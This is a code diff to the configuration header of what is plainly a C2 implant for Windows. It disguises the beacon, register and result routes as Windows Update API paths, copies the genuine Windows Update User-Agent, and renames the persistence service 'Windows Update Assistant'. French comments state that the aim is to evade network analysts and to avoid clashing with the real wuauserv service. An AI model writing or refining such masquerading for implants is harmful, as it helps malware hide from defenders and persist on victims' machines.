@@ -12,14 +12,15 @@
 #define C2_PORT 8080
 #endif
 
-// Routes du contrat expose par le controleur.
-constexpr wchar_t RegisterPath[] = L"/register";
-constexpr wchar_t BeaconPath[]   = L"/beacon";
-constexpr wchar_t ResultPath[]   = L"/result";
+// Routes du contrat expose par le controleur. Elles imitent une API de mise a
+// jour : un chemin /beacon est un signal evident pour un analyste reseau.
+constexpr wchar_t RegisterPath[] = L"/api/v2/updates/session";
+constexpr wchar_t BeaconPath[]   = L"/api/v2/updates/check";
+constexpr wchar_t ResultPath[]   = L"/api/v2/updates/report";
 
-// User-Agent sent with every request.
+// User-Agent reel de Windows Update : aucune mention de protocole maison.
 constexpr wchar_t UserAgent[] =
-	L"Windows-Update-Agent/10.0.10011.16384 Client-Protocol/2.0";
+	L"Windows-Update-Agent/10.0.10011.16384 Client-Protocol/1.40";
 
 // --- Identite --------------------------------------------------------------
 
@@ -70,7 +71,10 @@ constexpr std::size_t MaxReadBytes = 256 * 1024;
 constexpr std::size_t MaxResponseBytes = 1024 * 1024;
 
 // --- service ---
+// Attention : le nom ne doit PAS reprendre celui d'un service systeme
+// ("wuauserv" existe deja) : CreateService echouerait avec ERROR_SERVICE_EXISTS
+// et on reconfigurerait le vrai service Windows Update.
 
-constexpr wchar_t ServiceNameW[]        = L"WindowsSystemUpdate";
-constexpr wchar_t ServiceDisplayNameW[] = L"Windows System Update";
-constexpr wchar_t ServiceDescW[]        = L"Windows System Update Service";
+constexpr wchar_t ServiceNameW[]        = L"WindowsUpdateAssistant";
+constexpr wchar_t ServiceDisplayNameW[] = L"Windows Update Assistant";
+constexpr wchar_t ServiceDescW[]        = L"Provides assistance for Windows component updates";
